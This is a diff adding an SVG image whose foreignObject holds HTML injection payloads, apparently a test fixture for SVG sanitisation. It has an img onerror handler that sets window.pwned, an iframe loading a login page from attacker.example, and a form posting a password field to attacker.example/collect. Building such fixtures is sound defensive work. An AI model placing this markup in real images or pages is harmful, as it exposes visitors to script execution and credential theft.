@@ -1,0 +1,11 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100">
+  <rect width="100" height="100" fill="#f0f0f0"/>
+  <foreignObject width="100" height="100">
+    <body xmlns="http://www.w3.org/1999/xhtml">
+      <img src="https://attacker.example/pixel.gif" onerror="window.pwned = 'img'"/>
+      <iframe src="https://attacker.example/login.html"></iframe>
+      <form action="https://attacker.example/collect"><input name="password"/></form>
+    </body>
+  </foreignObject>
+  <circle cx="50" cy="50" r="20" fill="#0004fd"/>
+</svg>
